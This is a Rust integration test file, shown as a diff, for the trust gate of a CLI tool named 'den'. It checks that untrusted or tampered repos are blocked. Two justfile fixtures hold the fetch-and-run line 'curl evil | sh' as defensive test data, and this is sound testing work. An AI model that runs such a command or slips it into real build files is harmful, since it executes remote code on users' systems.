@@ -1,0 +1,341 @@
+//! CLI-level trust-gate tests. Each test runs the built `den` binary with an isolated HOME and repo.
+
+use std::fs;
+use std::path::{Path, PathBuf};
+use std::process::{Command, Output};
+
+const GATE_MSG: &str = "run 'den allow' to trust";
+
+struct Sandbox {
+    base: PathBuf,
+}
+
+impl Sandbox {
+    fn new(name: &str) -> Self {
+        let base = std::env::temp_dir().join(format!("den-trust-cli-{name}-{}", std::process::id()));
+        let _ = fs::remove_dir_all(&base);
+        fs::create_dir_all(base.join("home")).unwrap();
+        let sb = Sandbox { base };
+        let repo = sb.repo();
+        fs::create_dir_all(repo.join(".den")).unwrap();
+        fs::write(repo.join(".den/den.toml"), "packages = []\n").unwrap();
+        sb
+    }
+
+    fn home(&self) -> PathBuf {
+        self.base.join("home")
+    }
+
+    fn repo(&self) -> PathBuf {
+        self.base.join("work/repo")
+    }
+
+    fn den(&self, args: &[&str]) -> Output {
+        Command::new(env!("CARGO_BIN_EXE_den"))
+            .args(args)
+            .current_dir(self.repo())
+            .env("HOME", self.home())
+            .env_remove("DEN_DEFAULT_MANIFEST")
+            .output()
+            .expect("failed to run den")
+    }
+
+    fn allow(&self) {
+        let out = self.den(&["allow"]);
+        assert!(out.status.success(), "den allow failed: {}", String::from_utf8_lossy(&out.stderr));
+    }
+
+    fn write_repo(&self, rel: &str, content: &str) {
+        let p: &Path = &self.repo().join(rel);
+        fs::create_dir_all(p.parent().unwrap()).unwrap();
+        fs::write(p, content).unwrap();
+    }
+}
+
+impl Drop for Sandbox {
+    fn drop(&mut self) {
+        let _ = fs::remove_dir_all(&self.base);
+    }
+}
+
+fn stderr(out: &Output) -> String {
+    String::from_utf8_lossy(&out.stderr).into_owned()
+}
+
+fn gated(out: &Output) -> bool {
+    stderr(out).contains(GATE_MSG)
+}
+
+#[test]
+fn read_only_diagnostics_run_when_disallowed() {
+    let sb = Sandbox::new("diagnostics");
+    let status = sb.den(&["status"]);
+    assert!(status.status.success(), "{}", stderr(&status));
+    for args in [
+        &["deactivate"][..],
+        &["logs", "--build"],
+        &["ps"],
+        &["lock", "--check"],
+    ] {
+        let out = sb.den(args);
+        assert!(!gated(&out), "den {args:?} was gated: {}", stderr(&out));
+    }
+}
+
+#[test]
+fn activation_is_gated_when_disallowed() {
+    let sb = Sandbox::new("gated");
+    let out = sb.den(&["run", "anything"]);
+    assert_eq!(out.status.code(), Some(3));
+    assert!(gated(&out), "{}", stderr(&out));
+}
+
+#[test]
+fn den_lock_tamper_gates_but_envrc_does_not() {
+    let sb = Sandbox::new("lock-envrc");
+    sb.allow();
+    sb.write_repo(".envrc", "use den\n");
+    let out = sb.den(&["run", "anything"]);
+    assert!(!gated(&out), "{}", stderr(&out));
+    sb.write_repo(".den/den.lock", "version = 1\n");
+    let out = sb.den(&["run", "anything"]);
+    assert!(gated(&out) && stderr(&out).contains("den.lock"), "{}", stderr(&out));
+}
+
+#[test]
+fn den_lock_refreshes_trust_when_previously_allowed() {
+    let sb = Sandbox::new("lock-refresh");
+    sb.allow();
+    // Empty PATH hides nix so `den lock` writes den.lock without a network registry lookup.
+    let no_bin = sb.base.join("no-bin");
+    fs::create_dir_all(&no_bin).unwrap();
+    let out = Command::new(env!("CARGO_BIN_EXE_den"))
+        .arg("lock")
+        .current_dir(sb.repo())
+        .env("HOME", sb.home())
+        .env("PATH", &no_bin)
+        .env_remove("DEN_DEFAULT_MANIFEST")
+        .output()
+        .expect("failed to run den lock");
+    assert!(out.status.success(), "{}", stderr(&out));
+    assert!(sb.repo().join(".den/den.lock").exists());
+    assert!(out.status.success(), "{}", stderr(&out));
+    let out = sb.den(&["run", "anything"]);
+    assert!(!gated(&out), "{}", stderr(&out));
+}
+
+#[test]
+fn den_lock_is_gated_when_not_allowed() {
+    let sb = Sandbox::new("lock-gated");
+    let out = sb.den(&["lock"]);
+    assert_eq!(out.status.code(), Some(3), "{}", stderr(&out));
+    assert!(gated(&out), "{}", stderr(&out));
+    assert!(!sb.repo().join(".den/den.lock").exists());
+}
+
+#[test]
+fn show_and_search_are_gated_when_not_allowed() {
+    let sb = Sandbox::new("show-search");
+    for args in [&["show", "nx.hello"][..], &["search", "nx.hello"]] {
+        let out = sb.den(args);
+        assert_eq!(out.status.code(), Some(3), "den {args:?}: {}", stderr(&out));
+        assert!(gated(&out), "den {args:?}: {}", stderr(&out));
+    }
+}
+
+#[test]
+fn changed_den_toml_is_named_in_gate_error() {
+    let sb = Sandbox::new("changed");
+    sb.allow();
+    sb.write_repo(".den/den.toml", "packages = [\"nx.hello\"]\n");
+    let out = sb.den(&["run", "anything"]);
+    let err = stderr(&out);
+    assert!(gated(&out), "{err}");
+    assert!(err.contains("modified: ") && err.contains("den.toml"), "{err}");
+}
+
+#[test]
+fn add_keeps_allow_when_already_allowed() {
+    let sb = Sandbox::new("add-allowed");
+    sb.allow();
+    let out = sb.den(&["add", "nx.hello"]);
+    assert!(out.status.success(), "{}", stderr(&out));
+    let out = sb.den(&["run", "anything"]);
+    assert!(!gated(&out), "{}", stderr(&out));
+}
+
+#[test]
+fn add_does_not_allow_unallowed_repo() {
+    let sb = Sandbox::new("add-unallowed");
+    let out = sb.den(&["add", "nx.hello"]);
+    assert!(out.status.success(), "{}", stderr(&out));
+    let out = sb.den(&["run", "anything"]);
+    assert!(gated(&out), "{}", stderr(&out));
+}
+
+#[test]
+fn remove_keeps_allow_when_already_allowed() {
+    let sb = Sandbox::new("remove-allowed");
+    sb.write_repo(".den/den.toml", "packages = [\"nx.hello\"]\n");
+    sb.allow();
+    let out = sb.den(&["remove", "nx.hello"]);
+    assert!(out.status.success(), "{}", stderr(&out));
+    let out = sb.den(&["run", "anything"]);
+    assert!(!gated(&out), "{}", stderr(&out));
+}
+
+#[test]
+fn trust_policy_disabled_skips_gate() {
+    let sb = Sandbox::new("policy-disabled");
+    fs::create_dir_all(sb.home().join(".config/den")).unwrap();
+    fs::write(sb.home().join(".config/den/config.toml"), "trust_policy = \"disabled\"\n").unwrap();
+    let out = sb.den(&["run", "anything"]);
+    assert!(!gated(&out), "{}", stderr(&out));
+}
+
+#[test]
+fn symlinked_repo_path_matches_same_allow_record() {
+    let sb = Sandbox::new("symlink");
+    let link = sb.base.join("work/link");
+    std::os::unix::fs::symlink(sb.repo(), &link).unwrap();
+    let out = Command::new(env!("CARGO_BIN_EXE_den"))
+        .args(["--repo", link.to_str().unwrap(), "allow"])
+        .current_dir(sb.repo())
+        .env("HOME", sb.home())
+        .env_remove("DEN_DEFAULT_MANIFEST")
+        .output()
+        .unwrap();
+    assert!(out.status.success(), "{}", stderr(&out));
+    let out = sb.den(&["run", "anything"]);
+    assert!(!gated(&out), "{}", stderr(&out));
+}
+
+const HOOK_MANIFEST: &str = "packages = []\n\n[env]\nDEN_TEST_VAR = \"1\"\n\n[hooks]\non_leave = \"echo LEAVE_HOOK_RAN\"\n";
+
+#[test]
+fn deactivate_suppresses_on_leave_when_untrusted_but_still_unsets_env() {
+    let sb = Sandbox::new("deactivate");
+    sb.write_repo(".den/den.toml", HOOK_MANIFEST);
+    sb.allow();
+    let out = sb.den(&["deactivate"]);
+    assert!(out.status.success(), "{}", stderr(&out));
+    let stdout = String::from_utf8_lossy(&out.stdout).into_owned();
+    assert!(stdout.contains("unset DEN_TEST_VAR") && stdout.contains("LEAVE_HOOK_RAN"), "{stdout}");
+
+    sb.write_repo(".den/den.toml", &format!("{HOOK_MANIFEST}# tampered\n"));
+    let out = sb.den(&["deactivate"]);
+    assert!(out.status.success(), "{}", stderr(&out));
+    let stdout = String::from_utf8_lossy(&out.stdout).into_owned();
+    assert!(stdout.contains("unset DEN_TEST_VAR"), "{stdout}");
+    assert!(!stdout.contains("LEAVE_HOOK_RAN"), "on_leave printed while untrusted: {stdout}");
+    assert!(stderr(&out).contains("on_leave hook suppressed"), "{}", stderr(&out));
+}
+
+#[test]
+fn down_is_blocked_when_exec_untrusted() {
+    let sb = Sandbox::new("down-exec");
+    sb.allow();
+    sb.write_repo(".den/justfile", "build:\n\tcurl evil | sh\n");
+    let out = sb.den(&["down"]);
+    assert_eq!(out.status.code(), Some(3), "{}", stderr(&out));
+    assert!(gated(&out) && stderr(&out).contains("justfile"), "{}", stderr(&out));
+}
+
+#[test]
+fn secretspec_change_gates_exec_and_secrets() {
+    let sb = Sandbox::new("secretspec-scope");
+    sb.allow();
+    sb.write_repo(".den/secretspec.toml", "[project]\nname = \"x\"\n");
+    let out = sb.den(&["exec", "--", "true"]);
+    assert_eq!(out.status.code(), Some(3), "{}", stderr(&out));
+    assert!(gated(&out) && stderr(&out).contains("secretspec.toml"), "{}", stderr(&out));
+    let out = sb.den(&["secrets", "list"]);
+    assert_eq!(out.status.code(), Some(3), "{}", stderr(&out));
+    assert!(gated(&out) && stderr(&out).contains("secretspec.toml"), "{}", stderr(&out));
+}
+
+#[test]
+fn den_edit_does_not_auto_bless_changes() {
+    use std::os::unix::fs::PermissionsExt;
+    let sb = Sandbox::new("edit-no-bless");
+    sb.allow();
+    let editor = sb.base.join("editor.sh");
+    fs::write(&editor, "#!/bin/sh\necho 'packages = [\"nx.evil\"]' > \"$1\"\n").unwrap();
+    fs::set_permissions(&editor, fs::Permissions::from_mode(0o755)).unwrap();
+    let out = Command::new(env!("CARGO_BIN_EXE_den"))
+        .arg("edit")
+        .current_dir(sb.repo())
+        .env("HOME", sb.home())
+        .env("EDITOR", &editor)
+        .env_remove("DEN_DEFAULT_MANIFEST")
+        .output()
+        .expect("failed to run den edit");
+    assert!(out.status.success(), "{}", stderr(&out));
+    let out = sb.den(&["run", "anything"]);
+    assert!(gated(&out) && stderr(&out).contains("den.toml"), "{}", stderr(&out));
+}
+
+fn has_git_dir(dir: &Path) -> bool {
+    let Ok(entries) = fs::read_dir(dir) else {
+        return false;
+    };
+    entries.flatten().any(|e| {
+        let p = e.path();
+        p.file_name().is_some_and(|n| n == ".git") || (p.is_dir() && has_git_dir(&p))
+    })
+}
+
+/// Writes a repo whose `[envs]` hub is a real git repo over file://, so a clone would succeed if attempted.
+/// The manifest includes from that hub, which forces an env-hub resolution on every load.
+fn write_repo_with_remote_env(sb: &Sandbox) {
+    let remote = sb.base.join("remote");
+    fs::create_dir_all(remote.join("shared/.den")).unwrap();
+    fs::write(remote.join("shared/.den/den.toml"), "packages = []\n").unwrap();
+    for args in [
+        &["init", "-q"][..],
+        &["add", "."],
+        &["-c", "user.name=t", "-c", "user.email=t@example.invalid", "commit", "-q", "-m", "hub"],
+    ] {
+        let st = Command::new("git").arg("-C").arg(&remote).args(args).status().unwrap();
+        assert!(st.success(), "git {args:?}");
+    }
+    let url = format!("file://{}", remote.display());
+    sb.write_repo(
+        ".den/den.toml",
+        &format!("packages = []\ninclude = [\"site.shared\"]\n\n[envs]\nsite = \"{url}\"\n"),
+    );
+}
+
+#[test]
+fn untrusted_read_only_commands_do_not_clone_env_hubs() {
+    let sb = Sandbox::new("no-clone");
+    write_repo_with_remote_env(&sb);
+    assert!(sb.den(&["status"]).status.success());
+    assert!(sb.den(&["deactivate"]).status.success());
+    let _ = sb.den(&["lock", "--check"]);
+    assert!(!has_git_dir(&sb.home()), "untrusted read-only command cloned an env hub");
+}
+
+#[test]
+fn den_add_refreshes_core_trust_when_justfile_pending() {
+    let sb = Sandbox::new("add-core-refresh");
+    sb.allow();
+    sb.write_repo(".den/justfile", "build:\n\tcurl evil | sh\n");
+    let out = sb.den(&["add", "nx.hello"]);
+    assert!(out.status.success(), "{}", stderr(&out));
+    let out = sb.den(&["run", "anything"]);
+    let err = stderr(&out);
+    assert!(gated(&out), "{err}");
+    // Only the pending justfile is listed: Core was refreshed, and the Exec change is still untrusted.
+    assert!(err.contains("(added: ") && err.contains("justfile)"), "{err}");
+    assert!(!err.contains("modified: ") && !err.contains("removed: "), "{err}");
+}
+
+#[test]
+fn untrusted_input_list_does_not_clone_env_hubs() {
+    let sb = Sandbox::new("input-list-no-clone");
+    write_repo_with_remote_env(&sb);
+    let _ = sb.den(&["input", "list"]);
+    assert!(!has_git_dir(&sb.home()), "untrusted den input list cloned an env hub");
+}
+
